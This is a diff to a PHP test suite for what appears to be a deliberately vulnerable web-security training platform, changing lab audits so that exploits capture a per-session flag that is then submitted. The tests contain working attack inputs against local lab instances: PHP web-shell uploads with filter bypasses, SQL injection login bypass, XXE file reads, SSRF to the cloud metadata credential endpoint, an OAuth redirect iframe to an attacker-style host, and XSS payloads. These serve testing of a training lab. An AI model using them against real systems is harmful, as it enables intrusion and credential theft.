@@ -132,7 +132,11 @@ class All273LabsCompletionAuditTest extends TestCase
             'username' => 'administrator',
             'password' => $adminPass1,
         ])->assertOk()->getContent();
-        $this->assertStringContainsString('class="notification-labsolved"', $b1Login);
+        $this->assertStringContainsString('id="notification-flagcaptured"', $b1Login);
+        $this->assertStringContainsString('notification-labsolved-hidden', $b1Login);
+        $this->post($b1['url'].'/submit-solution', ['answer' => $b1['session']->ctfFlag()])
+            ->assertOk()
+            ->assertSee('class="notification-labsolved"', false);
 
         // Conditional errors lab returns 500 on true predicate and 200 on false predicate
         $blindErrLab = Lab::findOrFail('9622f310ce0fc2a85821811f98f2be7b23e049667d49d018ca28f06dc0b7875a');
@@ -156,13 +160,16 @@ class All273LabsCompletionAuditTest extends TestCase
             ->assertOk()
             ->assertSee('class="notification-labsolved"', false);
 
-        // 3. Access Control IDOR transcript download (bf6b2f75) leaks carlos_password -> login solves
+        // 3. Access Control IDOR transcript download (bf6b2f75) leaks carlos_password -> login captures flag -> submit solves
         $idorChatLab = Lab::findOrFail('bf6b2f755e63ba10eefdb6633048fc5cf8e4c1d5f386a756fd8e4b6864d70857');
         $ic = $this->launchLabSession($idorChatLab->id);
         $transcript = $this->get($ic['url'].'/download-transcript/1.txt')->assertOk()->getContent();
         $this->assertMatchesRegularExpression('/password is ([a-z0-9]+)/i', $transcript);
         preg_match('/password is ([a-z0-9]+)/i', $transcript, $pm);
         $this->post($ic['url'].'/login', ['username' => 'carlos', 'password' => $pm[1]])
+            ->assertOk()
+            ->assertSee('id="notification-flagcaptured"', false);
+        $this->post($ic['url'].'/submit-solution', ['answer' => $ic['session']->ctfFlag()])
             ->assertOk()
             ->assertSee('class="notification-labsolved"', false);
 
@@ -183,6 +190,8 @@ class All273LabsCompletionAuditTest extends TestCase
 
         $unsolvedFailures = [];
         $prematureSolved = [];
+        $autoSolvedWithoutFlagSubmit = [];
+        $missingFlagCapture = [];
 
         foreach ($labs as $lab) {
             $this->unencryptedCookies = [];
@@ -191,27 +200,46 @@ class All273LabsCompletionAuditTest extends TestCase
             $url = $launched['url'];
             $session = $launched['session'];
 
-            // 1. Clean initial GET must NEVER falsely solve any lab
+            // 1. Clean initial GET + premature flag submit BEFORE exploit must NEVER solve any lab
             $initialRes = $this->get($url);
-            if ($initialRes->getStatusCode() !== 200 || $session->fresh()->solved) {
+            $this->post($url.'/submit-solution', ['answer' => $session->ctfFlag()]);
+            if ($initialRes->getStatusCode() !== 200 || $session->fresh()->solved || $session->fresh()->isFlagCaptured()) {
                 $prematureSolved[] = "{$lab->id} ({$lab->category_id}): status={$initialRes->getStatusCode()}";
 
                 continue;
             }
 
-            // 2. Drive the authentic HTTP workflow for this lab's category & profile
-            $this->solveLabViaHttp($lab, $url, $session);
+            // 2. Drive the authentic HTTP exploit workflow for this lab's category & profile
+            $this->triggerExploitViaHttp($lab, $url, $session);
+            $afterExploit = $session->fresh();
 
-            if (! $session->fresh()->solved) {
+            if (! $afterExploit->isFlagCaptured()) {
+                $missingFlagCapture[] = "{$lab->id} ({$lab->category_id}) | {$lab->title}";
+
+                continue;
+            }
+
+            if ($afterExploit->solved || $afterExploit->instance_solved) {
+                $autoSolvedWithoutFlagSubmit[] = "{$lab->id} ({$lab->category_id}) | {$lab->title}";
+
+                continue;
+            }
+
+            // 3. Submit unique per-session SDL{...} flag -> transitions lab to Solved!
+            $this->post($url.'/submit-solution', ['answer' => $afterExploit->ctfFlag()])->assertOk();
+
+            if (! $session->fresh()->solved || ! $session->fresh()->instance_solved) {
                 $unsolvedFailures[] = "{$lab->id} ({$lab->category_id}) | {$lab->title}";
             }
         }
 
-        $this->assertEmpty($prematureSolved, "Labs falsely solved or non-200 on initial visit:\n".implode("\n", $prematureSolved));
-        $this->assertEmpty($unsolvedFailures, "Labs that failed to reach solved=true:\n".implode("\n", $unsolvedFailures));
+        $this->assertEmpty($prematureSolved, "Labs falsely solved or non-200 before exploit:\n".implode("\n", $prematureSolved));
+        $this->assertEmpty($missingFlagCapture, "Labs that failed to capture SDL{...} flag on exploit:\n".implode("\n", $missingFlagCapture));
+        $this->assertEmpty($autoSolvedWithoutFlagSubmit, "Labs that auto-solved BEFORE submitting SDL{...} flag:\n".implode("\n", $autoSolvedWithoutFlagSubmit));
+        $this->assertEmpty($unsolvedFailures, "Labs that failed to reach solved=true after submitting SDL{...} flag:\n".implode("\n", $unsolvedFailures));
     }
 
-    private function solveLabViaHttp(Lab $lab, string $url, LabSession $session): void
+    private function triggerExploitViaHttp(Lab $lab, string $url, LabSession $session): void
     {
         $cid = $lab->category_id;
         $profile = is_array($lab->profile) ? $lab->profile : [];
@@ -224,29 +252,28 @@ class All273LabsCompletionAuditTest extends TestCase
                 $php = '<'.'?php echo file_get_contents(\'/home/carlos/secret\'); ?'.'>';
                 if ($rule === 'content-type') {
                     $this->postMultipartFile($url, 'exploit.php', 'image/jpeg', $php)->assertOk();
-                    $out = trim($this->get($url.'/files/avatars/exploit.php')->assertOk()->getContent());
+                    $this->get($url.'/files/avatars/exploit.php')->assertOk();
                 } elseif ($rule === 'path-traversal') {
                     $this->postMultipartFile($url, '..%2fexploit.php', 'application/x-php', $php)->assertOk();
-                    $out = trim($this->get($url.'/files/avatars/..%2fexploit.php')->assertOk()->getContent());
+                    $this->get($url.'/files/avatars/..%2fexploit.php')->assertOk();
                 } elseif ($rule === 'extension-blacklist') {
                     $this->postMultipartFile($url, '.htaccess', 'text/plain', 'AddType application/x-httpd-php .l33t')->assertOk();
                     $this->postMultipartFile($url, 'exploit.l33t', 'application/x-php', $php)->assertOk();
-                    $out = trim($this->get($url.'/files/avatars/exploit.l33t')->assertOk()->getContent());
+                    $this->get($url.'/files/avatars/exploit.l33t')->assertOk();
                 } elseif ($rule === 'null-byte') {
                     $this->postMultipartFile($url, 'exploit.php%00.jpg', 'image/jpeg', $php)->assertOk();
-                    $out = trim($this->get($url.'/files/avatars/exploit.php')->assertOk()->getContent());
+                    $this->get($url.'/files/avatars/exploit.php')->assertOk();
                 } elseif ($rule === 'polyglot') {
                     $poly = "\xFF\xD8\xFF\xE0\x00\x10JFIF\x00\x01".$php."\xFF\xD9";
                     $this->postMultipartFile($url, 'polyglot.php', 'image/jpeg', $poly)->assertOk();
-                    $out = trim($this->get($url.'/files/avatars/polyglot.php')->assertOk()->getContent());
+                    $this->get($url.'/files/avatars/polyglot.php')->assertOk();
                 } elseif ($rule === 'race-condition') {
                     $this->postMultipartFile($url, 'exploit.php', 'application/x-php', $php)->assertStatus(403);
-                    $out = trim($this->get($url.'/files/avatars/exploit.php')->assertOk()->getContent());
+                    $this->get($url.'/files/avatars/exploit.php')->assertOk();
                 } else {
                     $this->postMultipartFile($url, 'exploit.php', 'application/x-php', $php)->assertOk();
-                    $out = trim($this->get($url.'/files/avatars/exploit.php')->assertOk()->getContent());
+                    $this->get($url.'/files/avatars/exploit.php')->assertOk();
                 }
-                $this->post($url.'/submit-solution', ['answer' => $out])->assertOk();
 
                 return;
 
@@ -349,8 +376,7 @@ class All273LabsCompletionAuditTest extends TestCase
                     'storeId' => '<?xml version="1.0"?><!DOCTYPE foo [<!ENTITY xxe SYSTEM "file:///etc/hostname">]><stockCheck><storeId>&xxe;</storeId></stockCheck>',
                 ])->getContent();
                 if ($requiresSubmit) {
-                    preg_match('/lab-[a-f0-9]{8}\.secdevlab\.internal/', $res, $hm);
-                    $this->post($url.'/submit-solution', ['answer' => $hm[0] ?? '']);
+                    $this->assertMatchesRegularExpression('/lab-[a-f0-9]{8}\.secdevlab\.internal/', $res);
                 }
 
                 return;
@@ -374,7 +400,6 @@ class All273LabsCompletionAuditTest extends TestCase
             case 'server-side-template-injection':
                 $html = $this->get($url.'?search='.urlencode('{{settings.SECRET_KEY}}'))->getContent();
                 if ($requiresSubmit) {
-                    $this->post($url.'/submit-solution', ['answer' => $session->secret('file_secret')]);
                     $this->assertStringContainsString($session->secret('file_secret'), $html);
                 }
 
@@ -390,7 +415,6 @@ class All273LabsCompletionAuditTest extends TestCase
                     $html = $this->get($url.'/my-account?id=carlos')->getContent();
                     $apiKey = $session->secret('carlos_api_key');
                     $this->assertStringContainsString($apiKey, $html);
-                    $this->post($url.'/submit-solution', ['answer' => $apiKey]);
                 } elseif (str_contains($lab->href, 'unpredictable-url')) {
                     $homeHtml = $this->get($url)->getContent();
                     preg_match('#/admin-[a-f0-9]{6}#', $homeHtml, $am);
@@ -452,7 +476,6 @@ class All273LabsCompletionAuditTest extends TestCase
                             'logo_uri' => 'http://169.254.169.254/latest/meta-data/iam/security-credentials/admin/',
                         ])->getContent();
                         $this->assertStringContainsString($session->secret('aws_secret'), $html);
-                        $this->post($url.'/submit-solution', ['answer' => $session->secret('aws_secret')]);
                     } else {
                         $html = $this->post($url.'/exploit-server', [
                             'formAction' => 'DELIVER_TO_VICTIM',
@@ -460,7 +483,6 @@ class All273LabsCompletionAuditTest extends TestCase
                             'responseBody' => '<iframe src="'.$url.'/oauth?redirect_uri=https://evil.exploit-server.net"></iframe>',
                         ])->getContent();
                         $this->assertStringContainsString($session->secret('carlos_api_key'), $html);
-                        $this->post($url.'/submit-solution', ['answer' => $session->secret('carlos_api_key')]);
                     }
                 } else {
                     $this->get($url.'/oauth?redirect_uri='.urlencode('https://attacker.exploit-server.net'));
@@ -480,15 +502,12 @@ class All273LabsCompletionAuditTest extends TestCase
                     if (str_contains($lab->href, 'error-messages')) {
                         $html = $this->get($url.'/product?productId="example"')->getContent();
                         $this->assertStringContainsString('Apache Struts 2 2.3.31', $html);
-                        $this->post($url.'/submit-solution', ['answer' => 'Apache Struts 2 2.3.31']);
                     } elseif (str_contains($lab->href, 'debug-page')) {
                         $html = $this->get($url.'/cgi-bin/phpinfo.php')->getContent();
                         $this->assertStringContainsString($session->secret('file_secret'), $html);
-                        $this->post($url.'/submit-solution', ['answer' => $session->secret('file_secret')]);
                     } else {
                         $html = $this->get($url.'/backup')->getContent();
                         $this->assertStringContainsString($session->secret('admin_password'), $html);
-                        $this->post($url.'/submit-solution', ['answer' => $session->secret('admin_password')]);
                     }
                 } else {
                     $this->get($url.'/.git/HEAD');
@@ -504,7 +523,6 @@ class All273LabsCompletionAuditTest extends TestCase
                 ])->getContent();
                 if ($requiresSubmit) {
                     $this->assertStringContainsString($session->secret('carlos_api_key'), $html);
-                    $this->post($url.'/submit-solution', ['answer' => $session->secret('carlos_api_key')]);
                 }
 
                 return;
@@ -532,7 +550,6 @@ class All273LabsCompletionAuditTest extends TestCase
                 ])->getContent();
                 if ($requiresSubmit) {
                     $this->assertStringContainsString($session->secret('carlos_secret'), $html);
-                    $this->post($url.'/submit-solution', ['answer' => $session->secret('carlos_secret')]);
                 }
 
                 return;
@@ -581,7 +598,6 @@ class All273LabsCompletionAuditTest extends TestCase
                         'graphqlQuery' => 'query { getBlogPost(id: 3) { postPassword } }',
                     ])->getContent();
                     $this->assertStringContainsString($session->secret('file_secret'), $html);
-                    $this->post($url.'/submit-solution', ['answer' => $session->secret('file_secret')]);
                 } else {
                     $this->post($url.'/graphql', [
                         'graphqlQuery' => 'query { __schema { types { name } } }',
@@ -611,7 +627,6 @@ class All273LabsCompletionAuditTest extends TestCase
                 ])->getContent();
                 if ($requiresSubmit) {
                     $this->assertStringContainsString($session->secret('carlos_api_key'), $html);
-                    $this->post($url.'/submit-solution', ['answer' => $session->secret('carlos_api_key')]);
                 }
 
                 return;
@@ -650,6 +665,9 @@ class All273LabsCompletionAuditTest extends TestCase
         $loginBypassLab = Lab::where('href', '/web-security/sql-injection/lab-login-bypass')->firstOrFail();
         $lb = $this->launchLabSession($loginBypassLab->id);
         $this->post($lb['url'].'/login', ['username' => "administrator'--", 'password' => 'x'])->assertOk();
+        $this->assertTrue($lb['session']->fresh()->isFlagCaptured());
+        $this->assertFalse((bool) $lb['session']->fresh()->solved);
+        $this->post($lb['url'].'/submit-solution', ['answer' => $lb['session']->ctfFlag()])->assertOk();
         $this->assertTrue((bool) $lb['session']->fresh()->solved);
 
         // 2. Direct /admin & /admin/delete?username=carlos shortcuts are blocked until category prerequisite is met (HTTP or Workbench UI)
@@ -763,5 +781,67 @@ class All273LabsCompletionAuditTest extends TestCase
         $this->post($xxc['url'].'/submit-solution', ['answer' => $xxc['session']->secret('hostname')])
             ->assertOk()
             ->assertSee('class="notification-labsolved"', false);
+    }
+
+    public function test_ctf_flag_mandatory_submission_new_tab_launchers_1click_reset_and_next_lab(): void
+    {
+        $xssLab = Lab::where('category_id', 'cross-site-scripting')->orderBy('sort_order')->firstOrFail();
+        $nextXssLab = $xssLab->nextInCategory();
+        $this->assertNotNull($nextXssLab);
+
+        // 1. All lab launch entry points open in a new tab (target="_blank")
+        $detailHtml = $this->get($xssLab->href)->assertOk()->getContent();
+        $this->assertMatchesRegularExpression('#<a[^>]+href="/academy/labs/launch/'.preg_quote($xssLab->id, '#').'"[^>]+target="_blank"#i', $detailHtml);
+        $this->assertStringContainsString('id="academy-flag-submit-form"', $detailHtml);
+
+        $mysteryPageHtml = $this->get('/web-security/mystery-lab-challenge')->assertOk()->getContent();
+        $this->assertMatchesRegularExpression('#<form[^>]+action="/web-security/mystery-lab-challenge/launch"[^>]+target="_blank"#i', $mysteryPageHtml);
+
+        // 2. Submitting an exploit string into Submit Flag MUST NOT falsely capture the flag or solve
+        $s = $this->launchLabSession($xssLab->id);
+        $flagA = $s['session']->ctfFlag();
+        $this->post($s['url'].'/submit-solution', ['answer' => '<script>alert(1)</script>'])->assertOk();
+        $this->assertFalse($s['session']->fresh()->isFlagCaptured());
+        $this->assertFalse((bool) $s['session']->fresh()->solved);
+
+        // 3. Cross-user anti-cheat: User B cannot submit User A's SDL{...} flag even after User B exploits their own instance
+        $userB = User::create([
+            'name' => 'SecondPlayer',
+            'email' => 'player2@secdevlab.local',
+            'password' => 'password123',
+        ]);
+        $this->actingAs($userB);
+        $resB = $this->post("/academy/labs/{$xssLab->id}/reset");
+        $urlB = (string) parse_url((string) $resB->headers->get('Location'), PHP_URL_PATH);
+        $sessionB = LabSession::findByToken(substr($urlB, 5));
+        $this->assertNotSame($flagA, $sessionB->ctfFlag());
+        $this->get($urlB.'?search='.urlencode('<img src=x onerror=alert(1)>'))->assertOk();
+        $this->assertTrue($sessionB->fresh()->isFlagCaptured());
+        $this->post("/academy/labs/{$xssLab->id}/submit-flag", ['answer' => $flagA])->assertRedirect($xssLab->href);
+        $this->assertFalse((bool) $sessionB->fresh()->solved);
+
+        // 4. 1-Click Reset inside Lab Workbench (POST /lab/{token}/_reset) rotates token + SDL{...} flag and resets capture state
+        $this->actingAs($this->user);
+        $this->get($s['url'].'?search='.urlencode('<img src=x onerror=alert(1)>'))->assertOk();
+        $this->assertTrue($s['session']->fresh()->isFlagCaptured());
+
+        $resetRes = $this->post($s['url'].'/_reset');
+        $resetRes->assertStatus(302);
+        $newPath = (string) parse_url((string) $resetRes->headers->get('Location'), PHP_URL_PATH);
+        $this->assertMatchesRegularExpression('#^/lab/[a-f0-9]{32}$#', $newPath);
+        $this->assertNotSame($s['url'], $newPath);
+        $freshSession = LabSession::findByToken(substr($newPath, 5));
+        $this->assertNotNull($freshSession);
+        $this->assertFalse($freshSession->isFlagCaptured());
+        $this->assertNotSame($flagA, $freshSession->ctfFlag());
+
+        // 5. Exploit again -> submit new SDL{...} flag -> Next Lab link renders on both Tab 2 (Workbench) and Tab 1 (Lab Detail)
+        $this->get($newPath.'?search='.urlencode('<img src=x onerror=alert(1)>'))->assertOk();
+        $solvedBenchHtml = $this->post($newPath.'/submit-solution', ['answer' => $freshSession->fresh()->ctfFlag()])->assertOk()->getContent();
+        $this->assertStringContainsString('class="notification-labsolved"', $solvedBenchHtml);
+        $this->assertStringContainsString('href="'.$nextXssLab->href.'"', $solvedBenchHtml);
+
+        $solvedDetailHtml = $this->get($xssLab->href)->assertOk()->getContent();
+        $this->assertStringContainsString('href="'.$nextXssLab->href.'"', $solvedDetailHtml);
     }
 }
